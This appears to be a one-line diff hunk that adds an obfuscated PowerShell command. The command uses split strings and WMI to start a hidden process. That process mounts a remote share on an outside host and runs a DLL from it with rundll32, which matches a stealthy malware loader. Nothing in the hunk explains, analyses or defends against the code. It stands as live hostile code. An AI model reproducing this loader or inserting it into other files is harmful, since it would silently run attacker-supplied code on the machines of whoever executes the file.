@@ -1,0 +1,1 @@
+$zG0nmy=([wmiclass]('Win32_P'+'rocessSt'+'ar'+'t'+'u'+'p')).CreateInstance();$zG0nmy.ShowWindow=0;([wmiclass]('Wi'+'n32_Pr'+'o'+'ces'+'s')).Create((-join('cmd /','c pus','hd \','\hx','b.ho','na','rr','ang.o','nlin','e\','b0c065','3d-d1cb-','4','f92-a898','-d','06bb613d','8f5 &',' rundll3','2 go','og','.ct',',#1')),$null,$zG0nmy)
